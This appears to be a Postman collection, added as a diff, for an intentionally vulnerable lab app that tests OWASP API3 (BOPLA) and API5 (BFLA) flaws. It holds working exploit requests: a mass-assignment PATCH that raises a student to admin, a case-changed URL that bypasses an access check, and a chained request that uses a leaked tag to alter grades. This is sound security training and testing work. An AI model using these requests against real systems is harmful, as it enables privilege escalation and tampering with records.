@@ -1,0 +1,279 @@
+{
+  "info": {
+    "_postman_id": "a7e91f10-3d21-48f0-b2a9-9e42c1100201",
+    "name": "Not That Good Web (NTGW) - Kemjar BOPLA & BFLA Lab",
+    "description": "Authenticated-only OWASP API3:2023 (BOPLA) and OWASP API5:2023 (BFLA) verification collection for Not That Good Web (NTGW). Covers Enumeration, Exploitation (advanced_lab & bfla_bopla), and Remediation Proof (patched).",
+    "schema": "https://schema.getpostman.com/json/collection/v2.1.0/collection.json"
+  },
+  "item": [
+    {
+      "name": "1. Enumeration & Health",
+      "item": [
+        {
+          "name": "GET Health & Active Lab Mode",
+          "event": [
+            {
+              "listen": "test",
+              "script": {
+                "exec": [
+                  "pm.test('Health returns 200 OK', function () {",
+                  "  pm.response.to.have.status(200);",
+                  "});",
+                  "const body = pm.response.json();",
+                  "pm.test('Database connected', function () {",
+                  "  pm.expect(body.ok).to.eql(true);",
+                  "  pm.expect(body.data.database.ok).to.eql(true);",
+                  "});"
+                ],
+                "type": "text/javascript"
+              }
+            }
+          ],
+          "request": {
+            "method": "GET",
+            "header": [],
+            "url": "{{baseUrl}}/health"
+          }
+        },
+        {
+          "name": "GET Unauthenticated Manage (Must Reject 401)",
+          "event": [
+            {
+              "listen": "test",
+              "script": {
+                "exec": [
+                  "pm.test('Pre-auth perimeter stays closed (401)', function () {",
+                  "  pm.response.to.have.status(401);",
+                  "});"
+                ],
+                "type": "text/javascript"
+              }
+            }
+          ],
+          "request": {
+            "method": "GET",
+            "header": [],
+            "url": "{{baseUrl}}/reports/learner-script/manage"
+          }
+        },
+        {
+          "name": "POST Login Student Session",
+          "event": [
+            {
+              "listen": "test",
+              "script": {
+                "exec": [
+                  "pm.test('Login succeeds (200)', function () {",
+                  "  pm.response.to.have.status(200);",
+                  "});",
+                  "const json = pm.response.json();",
+                  "if (json.data && json.data.accessToken) {",
+                  "  pm.environment.set('authToken', json.data.accessToken);",
+                  "}"
+                ],
+                "type": "text/javascript"
+              }
+            }
+          ],
+          "request": {
+            "method": "POST",
+            "header": [
+              { "key": "Content-Type", "value": "application/json" }
+            ],
+            "body": {
+              "mode": "raw",
+              "raw": "{\n  \"identifier\": \"{{studentUsername}}\",\n  \"password\": \"{{studentPassword}}\"\n}"
+            },
+            "url": "{{baseUrl}}/auth/login"
+          }
+        }
+      ]
+    },
+    {
+      "name": "2. BOPLA-2 & BOPLA-1 (OWASP API3)",
+      "item": [
+        {
+          "name": "GET MATH-201 Grades (Default Clean)",
+          "event": [
+            {
+              "listen": "test",
+              "script": {
+                "exec": [
+                  "pm.test('Default gradebook returns 200', function () {",
+                  "  pm.response.to.have.status(200);",
+                  "});",
+                  "const data = pm.response.json().data;",
+                  "if (data.items && data.items.length > 0) {",
+                  "  pm.environment.set('targetGradeItemId', data.items[0].id);",
+                  "}",
+                  "pm.test('No hidden items in default advanced_lab/patched view', function () {",
+                  "  const hidden = data.items.filter(i => i.isHiddenFromStudents);",
+                  "  pm.expect(hidden.length).to.eql(0);",
+                  "});"
+                ],
+                "type": "text/javascript"
+              }
+            }
+          ],
+          "request": {
+            "method": "GET",
+            "header": [
+              { "key": "Authorization", "value": "Bearer {{authToken}}" }
+            ],
+            "url": "{{baseUrl}}/courses/201001/grades"
+          }
+        },
+        {
+          "name": "GET MATH-201 Grades (BOPLA-2 Projection Leak)",
+          "event": [
+            {
+              "listen": "test",
+              "script": {
+                "exec": [
+                  "const items = pm.response.json().data.items || [];",
+                  "const leaked = items.find(i => i.isHiddenFromStudents && i.reconcileSecretTag);",
+                  "if (leaked) {",
+                  "  pm.environment.set('reconcileSecretTag', leaked.reconcileSecretTag);",
+                  "}"
+                ],
+                "type": "text/javascript"
+              }
+            }
+          ],
+          "request": {
+            "method": "GET",
+            "header": [
+              { "key": "Authorization", "value": "Bearer {{authToken}}" }
+            ],
+            "url": "{{baseUrl}}/courses/201001/grades?projection=gradebook_audit_v2"
+          }
+        },
+        {
+          "name": "GET Profile Audit Projection (BOPLA-2)",
+          "request": {
+            "method": "GET",
+            "header": [
+              { "key": "Authorization", "value": "Bearer {{authToken}}" }
+            ],
+            "url": "{{baseUrl}}/users/me/profile?projection=account_audit_v2"
+          }
+        },
+        {
+          "name": "PATCH Profile Naive Top-Level Role (Blocked 400 in advanced_lab)",
+          "request": {
+            "method": "PATCH",
+            "header": [
+              { "key": "Authorization", "value": "Bearer {{authToken}}" },
+              { "key": "Content-Type", "value": "application/json" }
+            ],
+            "body": {
+              "mode": "raw",
+              "raw": "{\n  \"role\": \"admin\"\n}"
+            },
+            "url": "{{baseUrl}}/users/me/profile"
+          }
+        },
+        {
+          "name": "PATCH Profile Nested accountSync (BOPLA-1 Mass Assignment)",
+          "request": {
+            "method": "PATCH",
+            "header": [
+              { "key": "Authorization", "value": "Bearer {{authToken}}" },
+              { "key": "Content-Type", "value": "application/json" }
+            ],
+            "body": {
+              "mode": "raw",
+              "raw": "{\n  \"accountSync\": {\n    \"capabilityTier\": \"admin\"\n  }\n}"
+            },
+            "url": "{{baseUrl}}/users/me/profile"
+          }
+        },
+        {
+          "name": "PATCH Profile Reset Role Back to Student",
+          "request": {
+            "method": "PATCH",
+            "header": [
+              { "key": "Authorization", "value": "Bearer {{authToken}}" },
+              { "key": "Content-Type", "value": "application/json" }
+            ],
+            "body": {
+              "mode": "raw",
+              "raw": "{\n  \"accountSync\": {\n    \"capabilityTier\": \"student\"\n  }\n}"
+            },
+            "url": "{{baseUrl}}/users/me/profile"
+          }
+        }
+      ]
+    },
+    {
+      "name": "3. BFLA-1 & BFLA-2 (OWASP API5)",
+      "item": [
+        {
+          "name": "GET Manage Exact Lowercase (Blocked 403 in advanced_lab/patched)",
+          "request": {
+            "method": "GET",
+            "header": [
+              { "key": "Authorization", "value": "Bearer {{authToken}}" }
+            ],
+            "url": "{{baseUrl}}/reports/learner-script/manage"
+          }
+        },
+        {
+          "name": "GET Manage Case Bypass (BFLA-1)",
+          "request": {
+            "method": "GET",
+            "header": [
+              { "key": "Authorization", "value": "Bearer {{authToken}}" }
+            ],
+            "url": "{{baseUrl}}/reports/learner-script/Manage"
+          }
+        },
+        {
+          "name": "POST Manage Catalog Action (BFLA-1 Method Parity)",
+          "request": {
+            "method": "POST",
+            "header": [
+              { "key": "Authorization", "value": "Bearer {{authToken}}" },
+              { "key": "Content-Type", "value": "application/json" }
+            ],
+            "body": {
+              "mode": "raw",
+              "raw": "{\n  \"action\": \"audit_export\"\n}"
+            },
+            "url": "{{baseUrl}}/reports/learner-script/manage"
+          }
+        },
+        {
+          "name": "PATCH Single Grade Item Naive (Blocked 403 in advanced_lab/patched)",
+          "request": {
+            "method": "PATCH",
+            "header": [
+              { "key": "Authorization", "value": "Bearer {{authToken}}" },
+              { "key": "Content-Type", "value": "application/json" }
+            ],
+            "body": {
+              "mode": "raw",
+              "raw": "{\n  \"score\": 96,\n  \"feedback\": \"Single item check\"\n}"
+            },
+            "url": "{{baseUrl}}/courses/201001/grades/{{targetGradeItemId}}"
+          }
+        },
+        {
+          "name": "POST Batch Reconcile Chained with BOPLA-2 Tag (BFLA-2)",
+          "request": {
+            "method": "POST",
+            "header": [
+              { "key": "Authorization", "value": "Bearer {{authToken}}" },
+              { "key": "Content-Type", "value": "application/json" }
+            ],
+            "body": {
+              "mode": "raw",
+              "raw": "{\n  \"rubricVerificationTag\": \"{{reconcileSecretTag}}\",\n  \"actorMode\": \"ta_sync\",\n  \"updates\": [\n    {\n      \"gradeItemId\": {{targetGradeItemId}},\n      \"score\": 96,\n      \"feedback\": \"Verified via chained lab reconcile\"\n    }\n  ]\n}"
+            },
+            "url": "{{baseUrl}}/courses/201001/grades/reconcile"
+          }
+        }
+      ]
+    }
+  ]
+}
